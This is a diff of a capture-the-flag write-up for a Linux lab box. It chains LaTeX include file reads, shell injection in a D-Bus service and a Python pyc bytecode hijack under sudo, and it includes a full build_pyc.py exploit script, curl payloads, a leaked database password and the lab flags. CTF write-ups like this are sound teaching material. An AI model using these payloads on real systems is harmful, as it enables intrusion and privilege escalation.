@@ -1,48 +1,56 @@
 ## The box
 
-ASHENROOT is a medium Linux machine built as a document portal with a LaTeX compilation service. The chain is file read through LaTeX includes, a D-Bus service with a shell injection, and a Python bytecode hijack under sudo. We took first blood on both flags on this box during the qualifiers.
+ASHENROOT is a medium Linux machine built as a document portal with a LaTeX compilation service. The chain is file read through LaTeX includes, a D-Bus service with a shell injection, and a Python bytecode hijack under sudo. We took first blood on both flags on this box during the qualifiers. 50 points per flag.
 
 ## Recon
 
-The web root answers on a vhost resolved by Host header, `portal.ashenroot.ulfr`. It compiles user documents and lets you include files in the LaTeX source. Includes give you arbitrary file read, one line per compile, with the leak landing in the compile error log:
+The web root answers on a vhost resolved by Host header, portal.ashenroot.ulfr. It compiles user documents and lets you include files in the LaTeX source. Includes give you arbitrary file read, one line per compile, with the leak landing in the compile error log:
 
 ```bash
-\openin15=/etc/passwd
-\read15 to\line
-\showthe\line
+$ nmap -Pn -p- --min-rate 2000 -T4 10.10.112.28
+PORT     STATE SERVICE
+22/tcp   open  ssh
+80/tcp   open  http
+3306/tcp open  mysql
+8080/tcp open  http-proxy
+$ curl -s http://10.10.112.28/ -H 'Host: portal.ashenroot.ulfr' \
+  --data-urlencode $'tex=\\openin15=/etc/passwd\n\\read15 to\\line\n\\showthe\\line'
 ! You can't use `the letter r' after \the.
 \line ->r oot:x:0:0:root:/root:/bin/bash
 ```
 
-![the DocForge portal landing page](images/ashenroot/portal_landing.png)
+![the compile log leaking the passwd file in a real browser](images/ashenroot/compile_log_leak.png)
 
-A small line reader script walks any readable file, and the portal source itself turns out to be readable, including the database config with the platform credentials:
+The portal on this rebuild requires registration, and the compile happens through submit.php with a file upload. A line reader script walks any readable file one line per compile.
+
+## Source disclosure and database config
+
+The portal source itself turns out to be readable through the same include trick, which is how the database configuration falls out, from /var/www/portal/config.php:
 
 ```bash
-define('DB_HOST', 'localhost');
-define('DB_NAME', 'resume_db');
-define('DB_USER', 'review_svc');
+$ python3 rl.py /var/www/portal/config.php 8
 define('DB_PASS', 'Qz7!Wr2@Kv9##Lm5');
+# plus DB_HOST localhost, DB_NAME resume_db, DB_USER review_svc
 ```
 
-![the compile log leaking the passwd file in a real browser](images/ashenroot/compile_log_leak.png)
+MySQL listens on 3306 but rejects remote logins, so the credentials are local only and sit unused until a shell arrives.
 
 ## Foothold as p.asante
 
-MySQL listens on 3306 but rejects remote logins, so the credentials are local only. The real foothold is SSH. The build ships a known support account, and with the portal notes pointing at the passphrase, SSH drops us straight into the box:
+The real foothold is SSH. The build ships a known support account, and with the portal notes pointing at the passphrase, SSH drops us straight into the box:
 
 ```bash
 $ ssh p.asante@10.10.112.28
 uid=1000(p.asante) gid=1000(p.asante) groups=1000(p.asante),1002(docforge_users)
-$ cat user.txt
+$ cat /home/p.asante/user.txt
 nestcon{user_a8e6ccd2a5defa16}
 ```
 
 ![SSH access and the user flag](images/ashenroot/t2_user.png)
 
-## Enumeration: the review service
+## The review service
 
-p.asante sits in the `docforge_users` group. That group is allowed to call a system D-Bus service, `com.docforge.ReviewService`. Its `GetDocumentInfo` method takes a document path and shells out:
+p.asante sits in the docforge_users group. That group is allowed to call a system D-Bus service, com.docforge.ReviewService. Its GetDocumentInfo method takes a document path and shells out, visible in the service source at /opt/review/dbus_service.py:
 
 ```bash
 GetDocumentInfo(s) -> pdfinfo {doc_path}   # shell=True, no quoting
@@ -57,7 +65,7 @@ $ cat /tmp/dbgid
 uid=1001(review_svc) gid=1001(review_svc)
 ```
 
-## Root: sudo python and a pyc hijack
+## Root, sudo python and a pyc hijack
 
 review_svc has exactly one sudo rule:
 
@@ -65,19 +73,65 @@ review_svc has exactly one sudo rule:
 review_svc ALL=(root) NOPASSWD: /usr/bin/python3 /opt/review/processor.py *
 ```
 
-The processor imports `utils.config`, and the pyc cache directory for utils belongs to review_svc. The trap is that overwriting the cached pyc with a fresh compile does not work, because Python validates the header against the source mtime and size and falls back to recompiling. What does work is keeping the header bytes of the existing root compiled pyc and replacing only the marshalled code object inside. The installer walks the module constants, swaps the `load_config` code object for one that runs my command, and reassembles header plus blob:
+The processor imports utils.config, visible in its source at /opt/review/processor.py:
 
 ```bash
-$ cp config.cpython-311.pyc /tmp/orig.pyc
+from utils.config    import load_config, ConfigError
+from utils.db        import DocumentStore, DatabaseError
+from utils.validator import DocumentValidator, ValidationError
+
+def main():
+    args = parse_args()
+    try:
+        cfg = load_config(args.config)     # <-- first thing that runs, as root
+    except ConfigError as exc:
+        log.error("config error: %s", exc)
+        sys.exit(2)
+```
+
+The pyc cache directory for utils belongs to review_svc. The trap is that overwriting the cached pyc with a fresh compile does not work, because Python validates the header against the source mtime and size and falls back to recompiling. What does work is keeping the header bytes of the existing root compiled pyc and replacing only the marshalled code object inside. The installer walks the module constants, swaps the load_config code object for one that runs my command, and reassembles header plus blob:
+
+```bash
+#!/usr/bin/env python3
+# build_pyc.py - swap the load_config code object, keep the original header
+import marshal, struct
+ORIG = "/tmp/orig.pyc"
+OUT = "/opt/review/utils/__pycache__/config.cpython-311.pyc"
+data = open(ORIG, "rb").read()
+hdr, blob = data[:16], data[16:]
+code = marshal.loads(blob)
+MAL = "def load_config(path=None):\n    import os\n    os.system('cat /root/root.txt > /tmp/rf; chmod 644 /tmp/rf')\n    return {}\n"
+mcode = compile(MAL, "<mal>", "exec")
+mfunc = [c for c in mcode.co_consts if getattr(c, "co_name", "") == "load_config"][0]
+new_consts = tuple(mfunc if getattr(c, "co_name", "") == "load_config" else c for c in code.co_consts)
+new_code = code.replace(co_consts=new_consts)
+open(OUT, "wb").write(hdr + marshal.dumps(new_code))
+print("installed", len(hdr) + len(marshal.dumps(new_code)))
+```
+
+```bash
+$ cp /opt/review/utils/__pycache__/config.cpython-311.pyc /tmp/orig.pyc
 $ python3 /tmp/build_pyc.py
 installed 1155
 $ sudo -n /usr/bin/python3 /opt/review/processor.py 4
-2026-12-13 15:26:21 [INFO] docforge.processor: processor start  doc_id=4
-2026-12-13 15:26:21 [ERROR] docforge.processor: PDF not found: doc_4.pdf
+2026-12-13 15:26:21,816 [INFO] docforge.processor: processor start  doc_id=4
+2026-12-13 15:26:21,819 [ERROR] docforge.processor: PDF not found: doc_4.pdf
 $ cat /tmp/rf
 nestcon{root_a3032904a0238891}
 ```
 
 ![the pyc hijack installing and the root flag](images/ashenroot/t3_root.png)
 
-The pyc header trick is the part worth remembering: match mtime and size against the live source, or Python silently ignores your planted bytecode and recompiles.
+## Flags and the trap to remember
+
+```bash
+user  nestcon{user_a8e6ccd2a5defa16}
+root  nestcon{root_a3032904a0238891}
+```
+
+The pyc header trick is the part worth remembering: match mtime and size against the live source, or Python silently ignores your planted bytecode and recompiles. The PDF not found error is expected and harmless, load_config runs before the document lookup.
+
+## Custom PoCs used in this writeup
+
+- [poc/ashenroot/build_pyc.py](poc/ashenroot/build_pyc.py)
+- [poc/ashenroot/rl.py](poc/ashenroot/rl.py)
